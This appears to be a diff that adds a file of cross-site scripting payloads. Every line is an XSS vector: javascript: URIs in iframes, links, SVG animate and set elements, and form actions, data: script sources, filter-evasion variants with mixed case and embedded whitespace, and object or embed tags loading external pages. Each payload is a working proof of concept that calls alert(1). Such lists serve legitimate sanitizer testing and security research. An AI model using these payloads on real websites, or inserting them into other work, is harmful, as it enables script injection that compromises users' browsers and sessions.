@@ -1,0 +1,23 @@
+<iframe src="javascript:alert(1)">
+<a href="javascript:alert(1)">XSS</a>
+<a href="JaVaScript:alert(1)">XSS</a>
+<a href=" 	javascript:alert(1)">XSS</a>
+<a href="javas	cript:alert(1)">XSS</a>
+<a href="javascript :alert(1)">XSS</a>
+<svg><a xlink:href="javascript:alert(1)"><text x="20" y="20">XSS</text></a>
+<svg><animate xlink:href=#xss attributeName=href values=javascript:alert(1) /><a id=xss><text x=20 y=20>XSS</text></a>
+<svg><animate xlink:href=#xss attributeName=href from=javascript:alert(1) to=1 /><a id=xss><text x=20 y=20>XSS</text></a>
+<svg><set xlink:href=#x attributeName=href to=javascript:alert(1) /><a id=x><text x=20 y=20>XSS</text></a>
+<script src="data:text/javascript,alert(1)"></script>
+<svg><script href="data:text/javascript,alert(1)" />
+<script>import('data:text/javascript,alert(1)')</script>
+<math><x href="javascript:alert(1)">blah
+<form><button formaction=javascript:alert(1)>XSS
+<form><input type=submit formaction=javascript:alert(1) value=XSS>
+<form action=javascript:alert(1)><input type=submit value=XSS>
+<svg><animate xlink:href=#xss attributeName=href dur=5s repeatCount=indefinite keytimes=0;0;1 values="https://portswigger.net?&semi;javascript:alert(1)&semi;0" /><a id=xss><text x=20 y=20>XSS</text></a>
+<embed code=https://portswigger-labs.net width=500 height=500 type=text/html>
+<object width=500 height=500 type=text/html><param name=url value=https://portswigger-labs.net>
+<object width=500 height=500 type=text/html><param name=code value=https://portswigger-labs.net>
+<object width=500 height=500 type=text/html><param name=movie value=https://portswigger-labs.net>
+<object width=500 height=500 type=text/html><param name=src value=https://portswigger-labs.net>
